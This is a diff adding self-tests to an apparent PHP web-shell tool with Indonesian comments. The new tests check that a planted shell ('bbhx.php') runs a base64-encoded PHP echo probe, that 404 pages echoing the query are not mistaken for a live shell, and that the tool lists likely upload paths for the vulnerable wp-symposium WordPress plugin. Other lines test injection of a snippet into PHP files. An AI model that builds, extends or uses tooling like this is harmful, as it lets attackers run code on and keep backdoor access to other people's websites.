@@ -997,6 +997,28 @@ function cmd_selftest() {
         && shell_url_action('http://x/s.php?a=1', 'panel') === 'http://x/s.php?a=1&bbhx=panel'
         && shell_url_action('http://x/s.php', 'panel', ['k' => 'abc']) === 'http://x/s.php?bbhx=panel&k=abc';
     $okUrlAct ? ok('shell_url_action OK (query builder ? / &, param k)') : bad('shell_url_action salah');
+    // verify_shell anti false-positive: 404 page yang mantulin query `?bbhx=echo BBHX_OK` gak boleh dianggap shell
+    $vp = verify_shell_probe(new Http('http://x'), 'http://x/bbhx1/bbhx.php');
+    $vq = [];
+    parse_str((string) parse_url($vp['url'], PHP_URL_QUERY), $vq);
+    $vCode = isset($vq['c']) ? base64_decode($vq['c'], true) : '';
+    $okVp = has($vp['url'], 'bbhx=php') && !has($vp['url'], $vp['token'])
+        && is_string($vCode) && has($vCode, $vp['token']) && has($vCode, 'echo ')
+        && verify_shell_body_ok('BBHX_OK') && verify_shell_body_ok("BBHX_OK\r\n")
+        && !verify_shell_body_ok('<html><head><link rel="canonical" href="http://x/a.php?bbhx=echo%20BBHX_OK"></head><body>Halaman ini tidak ada. Alamatnya mungkin salah ketik atau halamannya sudah dipindah.</body></html>')
+        && !verify_shell_body_ok('Halaman ini tidak ada: /a.php?bbhx=echo%20BBHX_OK')
+        && !verify_shell_body_ok('echo BBHX_OK');
+    $okVp ? ok('verify shell anti false-positive OK (aksi php + token acak gak ada di URL, body 404 yg mantulin query ditolak)')
+        : bad('verify shell probe: ' . json_encode([$vp, $vCode]));
+    $wpsSub = wps_candidates(new Http('http://h/blog'), 'http://h/blog/wp-content/plugins/wp-symposium/server/php/', 'bbhxabc', 'bbhx.php');
+    $wpsRoot = wps_candidates(new Http('http://h'), 'http://h/wp-content/plugins/wp-symposium/server/php/', 'bbhxabc', 'bbhx.php');
+    $okWps = in_array('http://h/bbhxabc/bbhx.php', $wpsSub, true)
+        && in_array('http://h/blog/bbhxabc/bbhx.php', $wpsSub, true)
+        && in_array('http://h/blog/wp-content/plugins/wp-symposium/server/php/bbhxabc/bbhx.php', $wpsSub, true)
+        && in_array('http://h/bbhxabc/bbhx.php', $wpsRoot, true)
+        && count($wpsSub) === count(array_unique($wpsSub)) && count($wpsSub) >= 8;
+    $okWps ? ok('wp-symposium kandidat cwd OK (script dir, root WP, root host/ancestor utk WP subdir, wp-admin/wp-content/plugins/uploads)')
+        : bad('wps_candidates: ' . json_encode($wpsSub));
     $snip = editor_inline_snippet();
     $inj1 = inject_snippet("<?php\ndeclare(strict_types=1);\nfunction bbhx_keep_me() {}\n");
     $inj2 = inject_snippet("no php tag here");
